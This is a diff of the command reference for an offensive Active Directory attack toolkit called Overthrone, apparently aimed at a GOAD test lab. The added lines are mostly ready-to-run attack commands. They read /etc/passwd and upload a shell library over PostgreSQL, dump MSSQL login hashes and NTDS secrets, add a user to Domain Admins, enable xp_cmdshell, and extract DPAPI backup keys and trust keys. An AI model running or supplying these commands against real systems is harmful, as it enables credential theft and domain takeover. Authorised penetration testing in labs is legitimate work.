@@ -1,4 +1,4 @@
-# Overthrone v0.5.1 - Complete Command Reference
+# Overthrone v0.6.0 - Complete Command Reference
 
 > Real usage examples for every command across all 9 crates.
 > Tested against GOAD-Light (WS2019 DCs) — `sevenkingdoms.local` (192.168.57.10)
@@ -1560,7 +1560,7 @@ ovt shell --target 192.168.57.10 --shell-type wmi
 
 Aliases: `ovt netexec`, `ovt cme`.
 
-NetExec/CrackMapExec-style multi-protocol host checker. Supports SMB, LDAP, WinRM, and RPC checks with concurrent host scanning.
+NetExec/CrackMapExec-style multi-protocol host checker. Supports SMB, LDAP, WinRM, RPC, PostgreSQL (`psql`), and MSSQL checks with concurrent host scanning.
 
 ```bash
 # Check SMB on a single host
@@ -1587,15 +1587,46 @@ ovt nxc smb 192.168.57.10,192.168.57.198,192.168.57.200 \
 
 # Only show positive results
 ovt nxc smb 192.168.57.0/24 -d sevenkingdoms.local -u vagrant -p vagrant --only-positive
+
+# PostgreSQL check (TLS probe, version, optional query and file transfer)
+ovt nxc psql 192.168.57.50 -u postgres -p postgres --query "SELECT version()"
+ovt nxc psql 192.168.57.50 -u postgres -p postgres --get-file /etc/passwd ./passwd
+ovt nxc psql 192.168.57.50 -u postgres -p postgres --put-file ./shell.so /tmp/shell.so
+
+# MSSQL check (TDS login, version, sysadmin)
+ovt nxc mssql 192.168.57.100 -u sa -p 'sa' --query "SELECT @@version"
+
+# Built-in modules
+ovt nxc smb 192.168.57.10 --list-modules
+ovt nxc smb 192.168.57.10 --module smb-signing,smb-v1
+ovt nxc smb 192.168.57.10 -u vagrant -p vagrant --module smb-admin
+ovt nxc smb 192.168.57.10 -u vagrant -p vagrant --module safe-shares
+
+# LDAP modules with module options (-o KEY=VALUE)
+ovt nxc ldap 192.168.57.10 -u vagrant -p vagrant --module ldap-ous,get-scriptpath,unconstrained-delegation
+ovt nxc ldap 192.168.57.10 -u vagrant -p vagrant --module tombstone -o ACTION=query
+ovt nxc ldap 192.168.57.10 -u vagrant -p vagrant --module modify-group -o GROUP="Domain Admins" USER=alice ACTION=add
+
+# MSSQL modules
+ovt nxc mssql 192.168.57.100 -u sa -p 'sa' --module mssql-get-sid,mssql-list-backups,mssql-local-hashes
 ```
 
 SMB output includes: dialect, signing requirement, SMBv1 acceptance, host name, domain, functional level, and `(Pwn3d!)` admin marker.
 
 | Flag | Default | What it does |
 |---|---|---|
-| `protocol` | required | `smb`, `ldap`, `winrm`, `rpc`, or `all` |
+| `protocol` | required | `smb`, `ldap`, `winrm`, `rpc`, `psql`, `mssql`, or `all` |
 | `targets` | required | Host(s), CIDR, comma/space separated |
 | `--only-positive` | `false` | Only print hosts with results |
+| `--module` | | Built-in module name(s), comma separated |
+| `--list-modules` | `false` | List the built-in module registry |
+| `-o`, `--option` | | Module option `KEY=VALUE` (repeatable) |
+| `--query` | | SQL query after `psql`/`mssql` login |
+| `--database` | `postgres` / `master` | Database for `psql`/`mssql` checks |
+| `--get-file REMOTE LOCAL` | | Download after `psql` login (repeatable) |
+| `--put-file LOCAL REMOTE` | | Upload after `psql` login (repeatable) |
+
+Module options: `tombstone` (`ACTION=query|secrets|restore|delete`, `ID=<guid>` for restore, `DN=<dn>` for delete), `add-user` (`NAME`, `PASSWORD`, `OU`, `DELETE=true`), `modify-group` (`GROUP`, `USER`, `ACTION=add|remove`), `mssql-databases` (`DATABASE`).
 
 ---
 
@@ -1618,6 +1649,11 @@ ovt mssql enable-xp-cmd-shell --target 192.168.57.100
 
 # Check if xp_cmdshell is enabled
 ovt mssql check-xp-cmd-shell --target 192.168.57.100
+
+# NetExec mssql parity: domain SID, backups, local SQL login hashes
+ovt mssql get-sid --target 192.168.57.100
+ovt mssql list-backups --target 192.168.57.100
+ovt mssql local-hashes --target 192.168.57.100
 ```
 
 | Subcommand | Flags | What it does |
@@ -1627,6 +1663,9 @@ ovt mssql check-xp-cmd-shell --target 192.168.57.100
 | `linked-servers` | `--target`/`-t` (required) | Enumerate linked servers |
 | `enable-xp-cmd-shell` | `--target`/`-t` (required) | Enable xp_cmdshell |
 | `check-xp-cmd-shell` | `--target`/`-t` (required) | Check xp_cmdshell status |
+| `get-sid` | `--target`/`-t` (required) | Query the domain SID (`SUSER_SID`) |
+| `list-backups` | `--target`/`-t` (required) | List backups from `msdb.dbo.backupset` |
+| `local-hashes` | `--target`/`-t` (required) | Dump local SQL login hashes from `sys.sql_logins` |
 
 ---
 
@@ -1761,6 +1800,12 @@ ovt secrets ntds-dit --ntds ./ntds.dit --system ./SYSTEM
 ovt secrets ntds --ntds ./ntds.dit --bootkey 0c8e...64hex -o secretsdump.out
 # With tombstoned (deleted) objects included
 ovt secrets ntds-dit --ntds ./ntds.dit --system ./SYSTEM --include-deleted
+
+# Remote DPAPI backup keys (elevated DC account required)
+ovt secrets backupkeys --target dc01.sevenkingdoms.local -d sevenkingdoms.local -u vagrant -p vagrant --export-dir ./backupkeys
+
+# Derive inter-realm trust keys (clear password or LSA_AUTH_INFORMATION hex)
+ovt secrets trust --from-domain sevenkingdoms.local --to-domain north.local --clear-password 'TrustP@ss1'
 ```
 
 | Subcommand | Required Flags | What it does |
